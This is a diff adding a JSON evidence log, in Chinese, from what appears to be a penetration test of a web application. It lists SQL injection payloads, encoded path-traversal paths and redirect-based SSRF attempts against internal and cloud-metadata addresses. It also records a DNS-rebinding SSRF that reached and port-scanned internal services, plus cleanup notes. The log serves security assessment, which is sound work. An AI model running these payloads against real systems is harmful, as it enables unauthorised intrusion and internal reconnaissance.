@@ -1,0 +1,100 @@
+{
+ "date": "2026-12-17",
+ "target": "https://yjkftzczczc.yjkft.bbroot.com",
+ "egress_target": "http://127.0.0.1:7897 (168.144.131.3)",
+ "sqli_probe": {
+  "file": "phase17/evidence/p17_sqli_probe.json",
+  "endpoints": [
+   "/api/admin/users?search=",
+   "/api/order/list?agentAccount=",
+   "/api/chat/sessions?agentAccount=",
+   "/api/cardkey/list?status=",
+   "/api/recharge/admin/list?status=",
+   "/api/chat/messages?sessionId=&viewerType=",
+   "/api/chat/online-status?agentAccount=",
+   "/api/domain/resolve?host=",
+   "/api/landing/check?domain="
+  ],
+  "payloads": [
+   "q7k2base",
+   "'",
+   "' AND 1=1--",
+   "' AND 1=2--",
+   "' OR 1=1--",
+   "' UNION SELECT 1--",
+   "' AND randomblob(50000000)--"
+  ],
+  "result": "全部端点响应码/数据结构/耗时/列表长度与基线一致，无 SQL 报错、无布尔差、无延时 → 阴性"
+ },
+ "nginx_static_traversal": {
+  "paths": [
+   "/uploads../package.json",
+   "/uploads/..%2fpackage.json",
+   "/uploads/%2e%2e/package.json",
+   "/uploads/%2e%2e/%2e%2e/package.json",
+   "/uploads/common/..%2f..%2fpackage.json",
+   "/uploads/%252e%252e%252fpackage.json",
+   "/assets/..%2fpackage.json",
+   "/landing../package.json",
+   "/landing/%2e%2e/package.json",
+   "/paypage/..%2f..%2fpackage.json"
+  ],
+  "result": "全部 400/404 nginx，未读到任何文件 → 阴性"
+ },
+ "oss_storage_probe": {
+  "file": "phase17/evidence/p17_oss_ssrf.json",
+  "actions": "storage_type=oss + oss_endpoint=http://127.0.0.1:1 / 127.0.0.1:80 / https://example.com + 假 AK/SK，随后 POST /api/admin/upload 上传 txt",
+  "result": "上传均 200 成功且仍落 /uploads/common/…（600ms 内），不访问 oss_endpoint → OSS 存储配置未生效/死配置，阴性",
+  "restore": "storage_type=local，oss_endpoint/oss_access_key/oss_secret_key/oss_bucket_name/oss_region 清空为 ''（这些 key 原不存在，现残留为默认值）"
+ },
+ "redirect_ssrf": {
+  "test": "POST /api/caiji/xianyu url=https://httpbingo.org/redirect-to?url=http://127.0.0.1:80/（及 127.0.0.1:3000、169.254.169.254）",
+  "result": "全部 code 1 '采集失败，目标返回状态码 403'；相同 redirect 到 https://example.com 则 code 0 采集成功 title=Example Domain → 重定向目标被再次校验/拦截，阴性"
+ },
+ "dns_rebinding_ssrf": {
+  "method": "rbndr.us 轮换 A 记录域名 68f89c4b.7f000001.rbndr.us（104.248.156.75 <-> 127.0.0.1，TTL 0），经 /api/caiji/xianyu 触发",
+  "evidence": [
+   "phase17/evidence/p17_rebinding_probe2.json",
+   "phase17/evidence/p17_rebind_portscan.json",
+   "phase17/evidence/p17_rebind_portscan2.json",
+   "phase17/evidence/p17_rebind_internal_paths.json",
+   "phase17/evidence/p17_rebind_upload_remote_image.json"
+  ],
+  "result_summary": "守卫在检查时解析到公网 IP 放行，fetch 阶段再次解析命中 127.0.0.1；在同一进程内可观察到三类结果：不允许访问内网地址(检查命中 127)、network timeout(检查/访问 公网 IP，目标不可达 15s)、以及内部服务响应(立即)。内部命中样本：:80 → 404；:3000 → 200 title=官方客服；:3306 → Parse Error Expected HTTP（非 HTTP 协议）；:22 → Parse Error（SSH banner）；:443 → HTTP 400；:6379/:2375/:2376/:5432/:25/:8000/:5001/:8080/:9000/:81/:1 → ECONNREFUSED（关闭）；:3001/:3002/:9200/:11211 无定论（仅 blocked/timeout）",
+  "internal_express_3000": [
+   {
+    "path": "/",
+    "resp": "code 0 采集成功 title=官方客服（SPA index）"
+   },
+   {
+    "path": "/api/settings/public/site_name",
+    "resp": "code 0 采集成功 title 空（JSON 200）"
+   },
+   {
+    "path": "/api/license/info",
+    "resp": "code 1 目标返回状态码 401（该路由在内部 :3000 存在，外部 nginx 直接 404）"
+   },
+   {
+    "path": "/api/auth/me",
+    "resp": "401"
+   },
+   {
+    "path": "/api/q7k2nonexistent",
+    "resp": "404"
+   }
+  ],
+  "note": "SSRF 仅能发出 GET 且无法附带 Authorization 头（query token 已测无效）；caiji 只回显 title/price/image/description 等解析字段，不可读 JSON 响应体"
+ },
+ "vps_probe_infra": {
+  "host": "104.248.156.75 (wb-src-pentest)",
+  "actions": [
+   "临时在 :80 起 python http.server 探针(标题 Q7K2PUB)",
+   "ufw allow 80/tcp comment q7k2tmp"
+  ],
+  "cleanup": "已 pkill 探针进程、删除 ufw 规则；复核 port80free / norule80"
+ },
+ "side_effects": [
+  "新增 4 个上传测试文件（/uploads/common/1797521848202-e8a963a12b194d67a781685cb5a30074.txt、1797521850583-5eee176dd49d44fa8d22be5c9165cf97.txt、1797521853323-50d323f7cfcd4f5db1371f406d0a4c56.txt、1797521863913-b214c9b5638d424e82cf20f15eb7d717.txt）",
+  "settings 新增 storage_type='local' 及 oss_endpoint/oss_access_key/oss_secret_key/oss_bucket_name/oss_region=''（原不存在，无删除接口）"
+ ]
+}
